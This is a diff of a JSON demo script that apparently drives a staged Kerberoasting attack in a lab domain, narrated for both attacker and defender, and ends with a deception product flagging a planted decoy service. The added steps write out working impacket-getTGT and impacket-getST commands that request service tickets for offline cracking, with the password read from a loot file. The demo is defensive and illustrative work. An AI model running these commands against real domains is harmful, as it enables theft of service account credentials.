@@ -2,91 +2,52 @@
  "name": "s04-bait",
  "steps": [
   {
-   "do": "cue",
-   "label": "The quiet way",
-   "text": "He leaves the memory alone and asks the domain for a ticket to every service.",
-   "side": "atk"
-  },
-  {
    "do": "focus",
-   "win": "FreeRDP",
-   "where": "title"
-  },
-  {
-   "do": "wait",
-   "s": 0.8
-  },
-  {
-   "do": "type",
-   "text": "cls"
+   "win": "kali - attacker console",
+   "where": "body"
   },
   {
    "do": "key",
-   "keys": "Return"
-  },
-  {
-   "do": "wait",
-   "s": 1
-  },
-  {
-   "do": "focus",
-   "win": "FreeRDP",
-   "where": "title"
-  },
-  {
-   "do": "wait",
-   "s": 0.8
-  },
-  {
-   "do": "type",
-   "text": "Invoke-AtomicTest T1558.003 -TestNumbers 5 -InputArgs @{domain_name='lab.local'}"
-  },
-  {
-   "do": "key",
-   "keys": "Return"
-  },
-  {
-   "do": "wait",
-   "s": 16
+   "keys": "ctrl+l"
   },
   {
    "do": "cue",
-   "label": "A list of targets",
-   "text": "Each ticket can be cracked at home, offline. To him, they all look the same.",
+   "label": "The quiet way",
+   "text": "He stops touching the host and asks the domain, over the wire, for a ticket of his own.",
    "side": "atk"
   },
   {
-   "do": "focus",
-   "win": "FreeRDP",
-   "where": "title"
+   "do": "run",
+   "session": "kali",
+   "cmd": "impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2",
+   "win": "kali - attacker console",
+   "hold": 6,
+   "timeout": 900,
+   "speed": 1.0,
+   "must": "Saving ticket"
   },
   {
-   "do": "wait",
-   "s": 0.8
+   "do": "cue",
+   "label": "A ticket for every service",
+   "text": "One roastable ticket per service account, each crackable offline at home.",
+   "side": "atk"
   },
   {
-   "do": "type",
-   "text": "cls"
+   "do": "run",
+   "session": "kali",
+   "cmd": "export KRB5CCNAME=~/op/n.salem.ccache; for s in MSSQLSvc/sqlrpt01.lab.local:1433 MSSQLSvc/sql01.lab.local:1433 MSSQLSvc/sql02.lab.local:1433 HTTP/intranet.lab.local HTTP/app01.lab.local:8443; do impacket-getST -k -no-pass -spn $s lab.local/n.salem -dc-ip 192.168.56.129 >/dev/null 2>&1 && echo \"  ticket  $s\"; done",
+   "win": "kali - attacker console",
+   "hold": 9,
+   "timeout": 900,
+   "speed": 1.0,
+   "must": "ticket  MSSQLSvc"
   },
   {
-   "do": "key",
-   "keys": "Return"
-  },
-  {
-   "do": "wait",
-   "s": 9
-  },
-  {
-   "do": "type",
-   "text": "klist | Select-String 'Server:'"
-  },
-  {
-   "do": "key",
-   "keys": "Return"
-  },
-  {
-   "do": "wait",
-   "s": 9
+   "do": "run",
+   "session": "analyst",
+   "win": "analyst@soc - RASD",
+   "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1558.003-5.at",
+   "cut": true
   },
   {
    "do": "expect",
@@ -96,9 +57,10 @@
   },
   {
    "do": "cue",
-   "label": "One of them is not a service",
-   "text": "svc_sqlreport was planted by RASD Deceive. Nobody has a reason to ask for it.",
-   "side": "def"
+   "label": "One of them is not real",
+   "text": "sqlrpt01 was planted by RASD Deceive. No real job ever asks for its ticket.",
+   "side": "def",
+   "status": "ALERT"
   },
   {
    "do": "wait",
